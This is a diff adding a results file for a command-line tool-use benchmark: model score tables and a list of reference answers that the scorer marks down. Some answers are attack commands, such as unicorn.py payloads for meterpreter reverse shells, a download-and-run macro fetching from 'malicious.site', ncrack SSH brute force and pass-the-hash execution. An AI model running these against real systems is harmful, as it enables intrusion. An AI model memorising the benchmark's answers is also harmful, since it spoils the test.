@@ -1,0 +1,207 @@
+HINTED MODE, the same 1,000 questions, x100
+  base      strict    tool_score 95.60  optional_f1 84.04  positional_f1 87.58  total_score 89.07  exact_match 66.20  format_error 0.10
+  base      thinking  tool_score 90.60  optional_f1 84.19  positional_f1 86.47  total_score 87.09  exact_match 66.30  format_error 0.50
+  grpo      strict    tool_score 93.40  optional_f1 89.40  positional_f1 90.97  total_score 91.26  exact_match 74.90  format_error 0.70
+  grpo      thinking  tool_score 97.60  optional_f1 91.71  positional_f1 93.04  total_score 94.12  exact_match 81.00  format_error 0.20
+  sft-grpo  strict    tool_score 84.30  optional_f1 83.06  positional_f1 87.75  total_score 85.04  exact_match 71.80  format_error 12.10
+  sft-grpo  thinking  tool_score 97.80  optional_f1 93.58  positional_f1 94.85  total_score 95.41  exact_match 84.20  format_error 0.00
+  no command found by the scorer, sft-grpo strict: 121 | of these, answer does not contain the tool name: 82
+DIFFERENCE IN TOTAL SCORE from the base model with the strict prompt (95% bootstrap interval over questions)
+  grpo      thinking  +5.05 (+4.11 to +6.02) | without the 28 commands that are also in the training file +5.17 | without the 33 prompts over 8,192 tokens +4.94
+  sft-grpo  thinking  +6.34 (+5.40 to +7.31) | without the 28 commands that are also in the training file +6.43 | without the 33 prompts over 8,192 tokens +6.20
+  grpo      strict    +2.19 (+1.07 to +3.27) | without the 28 commands that are also in the training file +2.19 | without the 33 prompts over 8,192 tokens +2.01
+  sft-grpo  strict    -4.03 (-5.91 to -2.17) | without the 28 commands that are also in the training file -4.14 | without the 33 prompts over 8,192 tokens -3.53
+  base      thinking  -1.98 (-3.27 to -0.70) | without the 28 commands that are also in the training file -1.89 | without the 33 prompts over 8,192 tokens -1.81
+  test queries that are also in the training file: 0
+BASE MODEL, strict prompt, ALL 5,000 questions, total score x100
+  unrestricted 56.49
+  restricted   69.40
+RELEASED CORRECT ANSWERS, scored as if a model had written them, all 5000
+  no tool point: 92 | no exact match: 98 | both: 4 | at least one: 186 | tool names with a slash: 77
+  score of these commands: tool 98.16, exact 98.04
+    sample_24 tool  | impacket-scripts/impacket-esentutl | {"--help|-h": null} | impacket-esentutl --help
+    sample_265  exact | mifare-classic-write-ndef | {"-y": null, "-i": "-"} | mifare-classic-write-ndef -y -i -
+    sample_655  exact | bpfc | {"--bypass|-b": null, "--cpp|-p": null, "--format|-f": "xt_bpf", "--input|-i": "-"} | bpfc --bypass --cpp --format xt_bpf --input -
+    sample_724  exact | rsmangler | {"--file|-f": "-", "--max|-x": "10", "--min|-m": "5", "--output|-o": "results.txt"} | rsmangler --file - --max 10 --min 5 --output results.txt
+    sample_727 tool  | php-defaults/php.default | {"-r": "echo \"Hello World\\n\";"} | php.default -r 'echo "Hello World\n";'
+    sample_799  exact | expect_timed-run | {} | expect_timed-run ping -c 4 8.8.8.8
+    sample_811  exact | unbuffer | {} | unbuffer ls -l /tmp
+    sample_813  exact | unbuffer | {} | unbuffer nmap -sS 192.168.1.1
+    sample_853  exact | dislocker-fuse | {"--force-block|-F": "2", "--fvek|-k": "fvek.bin", "--quiet|-q": null, "--volume|-V": "/dev/sda5"} | dislocker-fuse --force-block 2 --fvek fvek.bin --quiet --volume /dev/sda5 -- /tmp/fvek_mount
+    sample_859 tool  | shellfire/shellfire | {"--help|-h": null} | shellfire --help
+    sample_909  exact | rctest | {"-A": null, "-E": null, "-Y": "5"} | rctest -a -A -E -Y 5 hci0
+    sample_910  exact | rctest | {"-L": "30", "-O": "dump.pcap"} | rctest -d -L 30 -O dump.pcap 11:22:33:44:55:66
+    sample_912  exact | rctest | {"-C": "10", "-D": "500", "-N": "100"} | rctest -s -N 100 -C 10 -D 500 99:88:77:66:55:44
+    sample_914  exact | rctest | {"-B": "payload.bin", "-E": null, "-Y": "3"} | rctest -w -B payload.bin -E -Y 3 DE:AD:BE:EF:CA:FE
+    sample_920  exact | hackrf_transfer | {"-H": null, "-b": "10000000", "-f": "5800000000", "-r": "-"} | hackrf_transfer -H -b 10000000 -f 5800000000 -r -
+    sample_1007  exact | ni6 | {"--dst-addr|-d": "2001:db8::1", "--hop-limit|-c": "64", "--interface|-i": "eth0", "--subject-ipv6.|-6": "2001:db8::1"} | ni6 --dst-addr 2001:db8::1 --hop-limit 64 --interface eth0 --subject-ipv6 2001:db8::1
+    sample_1050 tool  | aflplusplus/afl-c++ | {"-c": null, "-o": "fuzzer_target.o"} | afl-c++ -c -o fuzzer_target.o fuzzer_target.cpp
+    sample_1051 tool  | aflplusplus/afl-c++ | {"-o": "fuzzme"} | afl-c++ -o fuzzme instrumented_code.c
+    sample_1056 tool  | aflplusplus/afl-cc | {"-dM": null, "-E": null} | afl-clang -dM -E macros.c
+    sample_1058 tool  | aflplusplus/afl-cc | {"-MD": null, "-MF": "deps.d", "-c": null} | afl-cc -MD -MF deps.d -c instrument.c
+    sample_1061 tool  | aflplusplus/afl-clang | {"-E": null, "-P": null} | afl-clang++ -E -P main.cpp
+    sample_1062 tool  | aflplusplus/afl-clang | {"-D": "DEBUG=1", "-U": "NDEBUG"} | afl-clang -D DEBUG=1 -U NDEBUG debug_build.c
+    sample_1063 tool  | aflplusplus/afl-clang++ | {"-std": "c++17", "-faligned-allocation": null, "-o": "fuzzme"} | afl-clang++ -std=c++17 -faligned-allocation -o fuzzme main.cpp
+    sample_1064 tool  | aflplusplus/afl-clang++ | {"-g": null, "-O0": null} | afl-clang++ -g -O0 test.c
+    sample_1065 tool  | aflplusplus/afl-clang++ | {"-dM": null, "-E": null} | afl-clang++ -dM -E macros.c
+    sample_1066 tool  | aflplusplus/afl-clang++ | {"-MD": null, "-MF": "deps.d"} | afl-clang++ -MD -MF deps.d deps.c
+    sample_1068 tool  | aflplusplus/afl-clang-fast++ | {"-gdwarf-4": null} | afl-clang-fast++ -gdwarf-4 debug_me.cpp
+    sample_1069 tool  | aflplusplus/afl-clang-fast++ | {"-fstack-protector-all": null, "-pthread": null} | afl-clang-fast++ -fstack-protector-all -pthread secure.cpp
+    sample_1072 tool  | aflplusplus/afl-clang-lto | {"-E": null, "-fno-exceptions": null} | afl-clang-lto++ -E -fno-exceptions driver.cpp
+    sample_1076 tool  | aflplusplus/afl-clang-lto | {"-g": null, "-ffunction-sections": null} | afl-clang-lto -g -ffunction-sections test.c
+    sample_1077 tool  | aflplusplus/afl-clang-lto | {"-std": "c++17", "-fno-rtti": null} | afl-clang-lto++ -std=c++17 -fno-rtti example.cpp
+    sample_1081 tool  | aflplusplus/afl-clang-lto | {"-fPIC": null, "-fsanitize": "address"} | afl-clang-lto -fPIC -fsanitize=address lib.c
+    sample_1082 tool  | aflplusplus/afl-clang-lto++ | {"-faligned-allocation": null, "-ffunction-sections": null, "-std": "c++17"} | afl-clang-lto++ -faligned-allocation -ffunction-sections -std=c++17 main.cpp
+    sample_1102 tool  | aflplusplus/afl-lto++ | {"-c": null, "-o": "fuzzer.o"} | afl-lto++ -c -o fuzzer.o fuzzer.cpp
+    sample_1155 tool  | copy-router-config/copy-router-config.pl | {} | copy-router-config.pl 192.168.10.1 192.168.10.200 readonly
+    sample_1163  exact | xsrfprobe | {"--delay|-d": "2", "--output|-o": "csrf_results"} | xsrfprobe --delay 2 --output csrf_results --url https://example.com/login
+    sample_1172  exact | nbtscan | {"--bandwidth|-b": "5000", "--file|-f": "-"} | nbtscan --bandwidth 5000 -f -
+    sample_1187 tool  | xplico/xplico-webui-stop | {} | xplico-webui-stop
+    sample_1188 tool  | xplico/xplico-webui-stop | {} | xplico-webui-stop
+    sample_1190 tool  | xplico/xplico-webui-stop | {} | xplico-webui-stop
+    sample_1192 tool  | xplico/xplico-webui-stop | {} | xplico-webui-stop
+    sample_1224 tool  | hamster | {} | hamster-sidejack
+    sample_1225 tool  | hamster | {} | hamster-sidejack
+    sample_1226  exact | arp | {"--numeric|-n": null, "--device|-i": "eth0"} | arp --numeric --device eth0 -a
+    sample_1281  exact | route | {"--cache|-C": null, "--numeric|-n": null, "--verbose|-v": null} | route --cache --numeric --verbose -4
+    sample_1301  exact | multimon-ng | {"--timestamp": null, "-a": "POCSAG512", "-f": "alpha", "-v": "2"} | multimon-ng --timestamp -a POCSAG512 -a POCSAG1200 -a POCSAG2400 -f alpha -v 2 -
+    sample_1304  exact | multimon-ng | {"-A": null, "-m": null, "-n": null} | multimon-ng -A -m -n -
+    sample_1379  exact | mongorestore | {"--archive": null, "--bypassDocumentValidation": null, "--db|-d": "analytics", "--gzip": null} | mongorestore --archive --bypassDocumentValidation --db analytics --gzip -
+    sample_1454  exact | freerdp-shadow-cli | {"/bind-address": "[::1]", "/monitors": "0,1", "/rect": "100,50,800,600"} | freerdp-shadow-cli /bind-address:[::1] /monitors:0,1 /rect:100,50,800,600
+    sample_1455  exact | freerdp-shadow-cli | {"+sec-ext": null, "-sec-nla": null, "/bind-address": "0.0.0.0", "/port": "4000"} | freerdp-shadow-cli +sec-ext -sec-nla /bind-address:0.0.0.0 /port:4000
+    sample_1456  exact | freerdp-shadow-cli | {"/buildconfig": null, "/help": null} | freerdp-shadow-cli /buildconfig /help
+    sample_1457  exact | wlfreerdp | {"/v": "192.168.1.100"} | wlfreerdp /v:192.168.1.100
+    sample_1458  exact | xfreerdp | {"/f": null, "/p": "secret", "/u": "admin", "/v": "192.168.1.50"} | xfreerdp /f /p:secret /u:admin /v:192.168.1.50
+    sample_1459  exact | xfreerdp | {"/clipboard": null, "/d": "CORP", "/u": "jdoe", "/v": "rdp.example.com:3390"} | xfreerdp /clipboard /d:CORP /u:jdoe /v:rdp.example.com:3390
+    sample_1517 tool  | util-linux/blockdev | {"--getsz": null} | blockdev --getsz /dev/sda
+    sample_1543  exact | psk-crack | {"--dictionary|-d": "-"} | psk-crack --dictionary - mixed_hashes.txt
+    sample_1686 tool  | grokevt/grokevt-ripdll | {} | grokevt-ripdll netapi32.dll netapi_messages.db
+    sample_1688  exact | 7z | {"-o": "/home/user/restored", "-p": "secret123"} | 7z x -o/home/user/restored -psecret123 secure_archive.7z
+    sample_1722 tool  | llvm-defaults/clang | {"-fsanitize": "address", "-fno-sanitize-recover": "address"} | clang++ -fsanitize=address -fno-sanitize-recover=address test.cpp
+    sample_1769 tool  | subversion/svnauthz | {} | svnauthz help
+    sample_1882 tool  | subversion/svn-hot-backup | {"--help|-h": null} | svn-hot-backup --help
+    sample_1889 tool  | subversion/svnwrap | {} | svnwrap svn checkout https://svn.example.com/repo project
+    sample_2008 tool  | john/androidfde2john | {} | androidfde2john /mnt/android/data_part /mnt/android/footer_part
+    sample_2009 tool  | john/androidfde2john | {} | androidfde2john userdata.bin cryptfooter.bin
+    sample_2010 tool  | john/androidfde2john | {} | androidfde2john part_data.img part_footer.img
+    sample_2012 tool  | john/androidfde2john | {} | androidfde2john /evidence/phone_data.img /evidence/phone_footer.img
+    sample_2016 tool  | john/deepsound2john | {} | deepsound2john secret_audio.ds
+    sample_2029 tool  | john/pdf2john | {} | pdf2john.pl report.pdf
+    sample_2208 tool  | metasploit-framework/msf-java_deserializer | {"--help|-h": null} | msf-java_deserializer --help
+    sample_2297 tool  | sliver/sliver-client | {"--help|-h": null} | sliver-client --help
+    sample_2298 tool  | sliver/sliver-client | {"--help|-h": null} | sliver-client --help
+    sample_2299 tool  | sliver/sliver-client | {"--help|-h": null} | sliver-client -h
+    sample_2330  exact | photorec | {"/log": null, "/d": "recovered_files"} | photorec /log /d recovered_files disk.img
+    sample_2331  exact | photorec | {"/debug": null, "/d": "output_dir"} | photorec /debug /d output_dir evidence.e01
+    sample_2332  exact | photorec | {"/log": null, "/d": "recup_sdb"} | photorec /log /d recup_sdb /dev/sdb
+    sample_2333  exact | photorec | {"/debug": null, "/log": null, "/d": "debug_recovery"} | photorec /debug /log /d debug_recovery backup.dd
+    sample_2397  exact | wireshark | {"-C": "security_audit", "--fullscreen": null, "-n": null} | wireshark --config-profile security_audit --fullscreen -n
+    sample_2424  exact | asn2deb | {"--asn|-a": "protocol.asn1", "--dbopts|-d": "-rfakeroot -uc -us", "--email|-e": "dev@example.org", "--name|-n": "Jane Doe", "--preserve|-p": null} | asn2deb --asn protocol.asn1 --dbopts '-rfakeroot -uc -us' --email dev@example.org --name 'Jane Doe' --preserve
+    sample_2425  exact | asn2deb | {"--asn|-a": "data.asn", "--dbopts|-d": "-b -uc", "--email|-e": "builder@local", "--name|-n": "Build Bot", "--preserve|-p": null} | asn2deb --asn data.asn --dbopts '-b -uc' --email builder@local --name 'Build Bot' --preserve
+    sample_2426  exact | asn2deb | {"--asn|-a": "interface.asn1", "--dbopts|-d": "-tc -uc", "--email|-e": "john@example.com", "--name|-n": "John Doe", "--preserve|-p": null} | asn2deb --asn interface.asn1 --dbopts '-tc -uc' --email john@example.com --name 'John Doe' --preserve
+    sample_2427  exact | asn2deb | {"--asn|-a": "model.asn1", "--dbopts|-d": "-B -uc", "--email|-e": "model@example.net", "--name|-n": "Modeler", "--preserve|-p": null} | asn2deb --asn model.asn1 --dbopts '-B -uc' --email model@example.net --name 'Modeler' --preserve
+    sample_2429  exact | idl2deb | {"--dbopts|-d": "-rfakeroot -uc -us", "--email|-e": "dev@example.com", "--idl|-i": "protocol.idl", "--name|-n": "John Doe"} | idl2deb --dbopts '-rfakeroot -uc -us' --email dev@example.com --idl protocol.idl --name 'John Doe'
+    sample_2430  exact | idl2deb | {"--dbopts|-d": "-b -uc", "--email|-e": "admin@test.org", "--idl|-i": "api.idl", "--name|-n": "Alice Smith", "--preserve|-p": null} | idl2deb --dbopts '-b -uc' --email admin@test.org --idl api.idl --name 'Alice Smith' --preserve
+    sample_2431  exact | idl2deb | {"--dbopts|-d": "-us -uc", "--email|-e": "support@net.io", "--idl|-i": "network.idl", "--name|-n": "Network Team", "--preserve|-p": null} | idl2deb --dbopts '-us -uc' --email support@net.io --idl network.idl --name 'Network Team' --preserve
+    sample_2432  exact | idl2deb | {"--dbopts|-d": "-rfakeroot -b", "--email|-e": "root@localhost", "--idl|-i": "spec.idl", "--name|-n": "Charlie Root", "--preserve|-p": null} | idl2deb --dbopts '-rfakeroot -b' --email root@localhost --idl spec.idl --name 'Charlie Root' --preserve
+    sample_2515  exact | agentxtrap | {"-c": "mycontext", "-D": "agentx"} | agentxtrap -c mycontext -Dagentx 1.3.6.1.6.3.1.1.5.3
+    sample_2525  exact | snmpdelta | {"--CT|-CT": null, "-CP": "5", "-Cp": "30"} | snmpdelta --CT --CP 5 -Cp 30 localhost 1.3.6.1.2.1.1.5.0
+    sample_2527  exact | snmpdelta | {"--Cl|-Cl": null, "-Cv": "10", "-Cp": "60"} | snmpdelta --Cl --Cv 10 -Cp 60 127.0.0.1 1.3.6.1.2.1.25.1.1.0
+    sample_2653 tool  | unicorn-magic | {} | python unicorn.py windows/meterpreter/reverse_https 192.168.1.5 443
+    sample_2654 tool  | unicorn-magic | {} | python unicorn.py windows/download_exec url=http://malicious.site/payload.exe macro
+    sample_2655 tool  | unicorn-magic | {} | python unicorn.py windows/meterpreter/reverse_https 10.0.0.10 8443 hta
+    sample_2656 tool  | unicorn-magic | {} | python unicorn.py windows/meterpreter/reverse_tcp 172.16.0.20 4444 dde
+    sample_2706  exact | calicoctl | {"--filename": "-"} | calicoctl replace --filename -
+    sample_3016 tool exact | dirbuster | {"-g": null, "-P": null, "-t": "20", "-u": "https://example.org/"} | java -jar DirBuster-1.0-RC1.jar -g -P -t 20 -u https://example.org/
+    sample_3017 tool exact | dirbuster | {"-R": null, "-l": "/custom/wordlist.txt", "-r": "/tmp/report.txt", "-u": "http://internal.app/"} | java -jar DirBuster-1.0-RC1.jar -R -l /custom/wordlist.txt -r /tmp/report.txt -u http://internal.app/
+    sample_3018 tool exact | dirbuster | {"-R": null, "-s": "/api/v1", "-t": "15", "-u": "https://api.example.net/"} | java -jar DirBuster-1.0-RC1.jar -R -s /api/v1 -t 15 -u https://api.example.net/
+    sample_3019 tool exact | dirbuster | {"-H": null, "-e": "asp,aspx", "-r": "/reports/shop.txt", "-u": "https://shop.example.com/"} | java -jar DirBuster-1.0-RC1.jar -H -e asp,aspx -r /reports/shop.txt -u https://shop.example.com/
+    sample_3120  exact | gencat | {"--new": null, "--output|-o": "new.cat"} | gencat --new --output new.cat -
+    sample_3121  exact | gencat | {"--new": null, "--output|-o": "catalog.out"} | gencat --new --output catalog.out -
+    sample_3125  exact | memusage | {"--data|-d": "trace.dat", "--mmap|-m": null} | memusage --data trace.dat --mmap java -jar app.jar
+    sample_3148  exact | sotruss | {"--from|-F": "libc.so", "--output|-o": "ls_trace.out"} | sotruss --from libc.so --output ls_trace.out -- /usr/bin/ls
+    sample_3149  exact | sotruss | {"--to|-T": "libssl.so", "--output|-o": "network_calls.log"} | sotruss --to libssl.so --output network_calls.log -- curl https://example.com
+    sample_3420 tool  | crack/Crack-Reporter | {"--help|-h": null} | Crack-Reporter --help
+    sample_3475 tool  | pth-winexe | {"--authentication-file|-A": "/creds.txt", "--debug-stdout": null} | winexe --authentication-file /creds.txt --debug-stdout //172.16.0.20 net user
+    sample_3486  exact | pth-wmis | {"--log-basename|-l": "/var/log/wmis_debug", "--netbiosname|-n": "KALI-ATTACKER"} | pth-wmis --log-basename /var/log/wmis_debug --netbiosname KALI-ATTACKER //172.16.5.20 netstat -an
+    sample_3608  exact | d2j-smali | {"--output|-o": "stdin.dex"} | d2j-smali --output stdin.dex --
+    sample_3720  exact | wifi_coconut | {"--pcap": "-", "--quiet": null} | wifi_coconut --pcap - --quiet
+    sample_4220  exact | l2test | {} | l2test -n 11:22:33:44:55:66
+    sample_4271  exact | btvirt | {"--debug|-d": null, "-l": "3"} | btvirt --debug -l3
+    sample_4561  exact | sudo | {"--preserve-env|-E": null, "--user|-u": "alice"} | sudo --preserve-env -u alice ls -la
+    sample_4620  exact | dc3dd | {"hash": ["md5", "sha256"], "if": "/dev/sdb", "of": "/evidence.img"} | dc3dd hash=md5 hash=sha256 if=/dev/sdb of=/evidence.img
+    sample_4621 tool  | watobo/watobo | {"--help|-h": null} | watobo --help
+    sample_4622 tool  | watobo/watobo | {"--help|-h": null} | watobo --help
+    sample_4623 tool  | watobo/watobo | {"--help|-h": null} | watobo --help
+    sample_4624 tool  | watobo/watobo | {"--help|-h": null} | watobo --help
+    sample_4684  exact | ncrack | {"-f": null, "-T": "5", "-P": "pass.txt", "-U": "users.txt"} | ncrack -f -T5 -P pass.txt -U users.txt ssh://10.0.0.5
+    sample_4703  exact | hotpatcher | {"-l": "debug.so", "-s": "setup", "-v": "vvv"} | hotpatcher -l debug.so -s setup -vvv 1111
+    sample_4724 tool  | aflplusplus/afl-c++ | {"-g": null, "-fdebug-compilation-dir": "/build"} | afl-c++ -g -fdebug-compilation-dir /build program.c
+    sample_4725 tool  | aflplusplus/afl-c++ | {"-fopenmp": null, "-fopenmp-version": "50"} | afl-c++ -fopenmp -fopenmp-version 50 parallel.cpp
+    sample_4726 tool  | aflplusplus/afl-cc | {"-c": null, "-include": "custom.h"} | afl-cc -c -include custom.h module.c
+    sample_4727 tool  | aflplusplus/afl-clang | {"-fPIC": null, "-fno-builtin": null} | afl-clang++ -fno-builtin -fPIC app.c
+    sample_4728 tool  | aflplusplus/afl-clang | {"-fsanitize": "address", "-fsanitize-address-use-after-return": "runtime"} | afl-clang -fsanitize=address -fsanitize-address-use-after-return=runtime target.c
+    sample_4731 tool  | aflplusplus/afl-clang-fast | {"-c": null, "-o": "main.o"} | afl-clang-fast -c -o main.o main.c
+    sample_4732 tool  | aflplusplus/afl-clang-fast | {"-fopenmp": null, "-o": "fuzzer"} | afl-clang-fast -fopenmp -o fuzzer fuzz.c
+    sample_4733 tool  | aflplusplus/afl-clang-fast++ | {"-g": null, "-o": "debug_fuzzer"} | afl-clang-fast++ -g -o debug_fuzzer test.cpp
+    sample_4734 tool  | aflplusplus/afl-clang-fast++ | {"-fsanitize": "address", "-o": "asan_fuzz"} | afl-clang-fast++ -fsanitize=address -o asan_fuzz instrumented.cpp
+    sample_4737 tool  | aflplusplus/afl-g++ | {"-c": null} | afl-g++ -c main.cpp
+    sample_4738 tool  | aflplusplus/afl-g++ | {"-o": "myprogram"} | afl-g++ -o myprogram input.cc
+    sample_4739 tool  | aflplusplus/afl-g++ | {"-S": null} | afl-g++ -S foo.cpp
+    sample_4740 tool  | aflplusplus/afl-g++ | {"--version": null} | afl-g++ --version
+    sample_4759 tool  | afl-ld-lto | {"--help|-h": null} | afl-lto --help
+    sample_4760 tool  | aflplusplus/afl-lto++ | {"-fstack-protector-all": null, "-c": null, "-o": "secure_protected.o"} | afl-lto++ -fstack-protector-all -c -o secure_protected.o secure.c
+    sample_4772 tool  | aflplusplus/afl-plot | {} | afl-plot /results/fuzz1 /results/plots1
+    sample_4773 tool  | aflplusplus/afl-plot | {} | afl-plot my_fuzz_session my_plots_folder
+    sample_4793 tool  | opentaxii/opentaxii-sync-data | {} | opentaxii-sync-data setup.yaml
+    sample_4945  exact | svcrack | {"--dictionary|-d": "-", "--externalip|-x": "203.0.113.5", "--quiet|-q": null, "--username|-u": "guest"} | svcrack --dictionary - --externalip 203.0.113.5 --quiet --username guest 10.10.10.10
+    sample_5000 tool  | netexec | {"--no-progress": null, "--verbose": null} | nxc --no-progress --verbose ldap 10.0.0.5
+    sample_5002 tool  | netexec | {"-6": null, "--debug": null} | nxc -6 --debug rdp 192.168.56.101
+    sample_5052  exact | tcpreplay | {"--intf1|-i": "eth1", "--verbose|-v": null, "--decode|-A": "-n -v"} | tcpreplay --intf1 eth1 --verbose --decode '-n -v' data.pcap
+    sample_5198  exact | vim.nox | {"--clean": null, "+": null} | vim.nox --clean + test.sh
+    sample_5275  exact | mkinitramfs | {"-k": null, "-o": "/tmp/initrd.img"} | mkinitramfs -k -o /tmp/initrd.img $(uname -r)
+    sample_5334 tool  | silenttrinity/silenttrinity | {"--help|-h": null} | silenttrinity --help
+    sample_5335 tool  | silenttrinity/silenttrinity | {} | silenttrinity client
+    sample_5409 tool  | lvm2/lvm | {} | lvm config
+    sample_5410 tool  | lvm2/lvm | {} | lvm dumpconfig
+    sample_5729  exact | pdfcrack | {"--loadState|-l": "state.save", "--owner|-o": null, "--quiet|-q": null} | pdfcrack --loadState state.save --owner --quiet -f secured.pdf
+    sample_5731  exact | pdfcrack | {"--quiet|-q": null, "--wordlist|-w": "rockyou.txt"} | pdfcrack --quiet --wordlist rockyou.txt -f confidential.pdf
+    sample_5751  exact | gobuster | {"--no-progress|-z": null, "--wordlist|-w": "-"} | gobuster dns --no-progress --wordlist -
+    sample_5753  exact | gobuster | {"--no-error": null, "--threads|-t": "30", "--wordlist|-w": "-"} | gobuster dir --no-error --threads 30 --wordlist -
+    sample_5886  exact | dcfldd | {"bs": "512", "count": "1024", "hash": "md5", "if": "disk.img", "of": "copy.img"} | dcfldd bs=512 count=1024 hash=md5 if=disk.img of=copy.img
+    sample_5887  exact | dcfldd | {"errlog": "error.log", "if": "source.bin", "of": "output.bin", "skip": "2048"} | dcfldd errlog=error.log if=source.bin of=output.bin skip=2048
+    sample_5888  exact | dcfldd | {"limit": "1000", "of": "pattern.txt", "textpattern": "SECRET"} | dcfldd limit=1000 of=pattern.txt textpattern=SECRET
+    sample_5889  exact | dcfldd | {"hash": "md5,sha1", "status": "on", "statusinterval": "50"} | dcfldd hash=md5,sha1 status=on statusinterval=50
+    sample_6182 tool  | ravc2 | {} | RAVC2_USER=42 ravc2 commit 'Fix buffer overflow' main.c utils.h
+    sample_6409 tool  | util-linux/blockdev | {"--getsz": null} | blockdev --getsz /dev/sda
+    sample_6410 tool  | util-linux/blockdev | {"--setro": null} | blockdev --setro /dev/sdb
+    sample_6411 tool  | util-linux/blockdev | {"--getioopt": null} | blockdev --getioopt /dev/sda
+    sample_6423  exact | choom | {"--adjust|-n": "-500", "--pid|-p": "1234"} | choom --adjust -500 --pid 1234
+    sample_6425  exact | choom | {"--adjust|-n": "500"} | choom --adjust 500 -- python3 script.py
+    sample_6432  exact | chrt | {"--rr|-r": null} | chrt --rr 30 stress-ng --cpu 2
+    sample_6453 tool  | util-linux/findfs | {} | findfs LABEL=MYDATA
+    sample_6454 tool  | util-linux/findfs | {} | findfs PARTUUID=a1b2c3d4-e5f6-7890-g1h2-i3j4k5l6m7n8
+    sample_6455 tool  | util-linux/findfs | {} | findfs PARTLABEL=ROOTFS
+    sample_6456 tool  | util-linux/findfs | {} | findfs UUID=abcdef01-2345-6789-abcd-ef0123456789
+    sample_6460 tool  | util-linux/findmnt | {"--output|-o": "SOURCE,TARGET", "--types|-t": "ext4,xfs"} | findmnt --output SOURCE,TARGET --types ext4,xfs
+    sample_6487  exact | getopt | {"--longoptions|-l": "alpha,beta:,gamma", "--name|-n": "mytool", "--options|-o": "ab:c"} | getopt --longoptions alpha,beta:,gamma --name mytool --options ab:c -- --alpha --beta=2 arg1
+    sample_6488  exact | getopt | {"--longoptions|-l": "help,verbose", "--options|-o": "h:v", "--unquoted|-u": null} | getopt --longoptions help,verbose --options h:v --unquoted -- --help --verbose
+    sample_6489  exact | getopt | {"--longoptions|-l": "file:", "--options|-o": "f:", "--quiet|-q": null, "--shell|-s": "bash"} | getopt --longoptions file: --options f: --quiet --shell bash -- --file=data.txt input
+    sample_6518  exact | ionice | {"--class|-c": "2", "--classdata|-n": "3"} | ionice --class 2 --classdata 3 tar -cf archive.tar /home/user
+    sample_6550  exact | linux32 | {"--mmap-page-zero|-Z": null, "--uname-2.6": null} | linux32 --mmap-page-zero --uname-2.6 uname -a
+    sample_6717  exact | setarch | {"--addr-no-randomize|-R": null, "--whole-seconds|-S": null} | setarch --addr-no-randomize --whole-seconds uname -a
+    sample_6726  exact | setpriv | {"--init-groups": null, "--reuid": "alice"} | setpriv --init-groups --reuid alice ls -l
+    sample_6772  exact | taskset | {"--cpu-list|-c": null} | taskset --cpu-list 0,1 sshd -b 1024
+    sample_6821  exact | enosys | {"--syscall|-s": "open"} | enosys --syscall open -- ls
+    sample_6822  exact | enosys | {"--ioctl|-i": "0x5401"} | enosys --ioctl 0x5401 -- cat /etc/passwd
+    sample_6876  exact | pipesz | {"--set|-s": "1048576", "--fd|-n": "3"} | pipesz --set 1048576 --fd 3 -- cat /etc/passwd
+    sample_6877  exact | pipesz | {"--set|-s": "65536", "--stdin|-i": null, "--verbose|-v": null} | pipesz --set 65536 --stdin --verbose -- grep error /var/log/syslog
+    sample_7079  exact | phonefy | {"--extension|-e": "csv", "--output_folder|-o": "/results", "--quiet": null} | phonefy --extension csv --output_folder /results --quiet --numbers +1234567890 +0987654321
+    sample_7094 tool  | llvm-defaults/clang | {"-c": null} | clang -c test.c
+    sample_7145  exact | clang-query | {"--extra-arg": "-DDEBUG", "-p": "/tmp/compile_db"} | clang-query --extra-arg -DDEBUG -p /tmp/compile_db test.c
+    sample_7447  exact | llvm-reduce | {"-j": "2", "--test": "repro.sh", "--test-arg": "--arg1 value1"} | llvm-reduce -j 2 --test repro.sh --test-arg '--arg1 value1' crash.ll
+    sample_7821  exact | fragrouter | {"-i": "eth0"} | fragrouter -i eth0 -F1
+    sample_8007  exact | delv | {"+[no]short": null} | delv +short example.com A
+    sample_8016  exact | mdig | {"+short": null, "+tcp": null} | mdig +short +tcp A example.com
+    sample_8017  exact | mdig | {"+dnssec": null, "+edns=0": null, "-x": "192.168.1.10"} | mdig +dnssec +edns=0 -x 192.168.1.10
+    sample_8018  exact | mdig | {"+crypto": null, "+multiline": null, "+norecurse": null} | mdig +crypto +multiline +norecurse AAAA ipv6.test.com
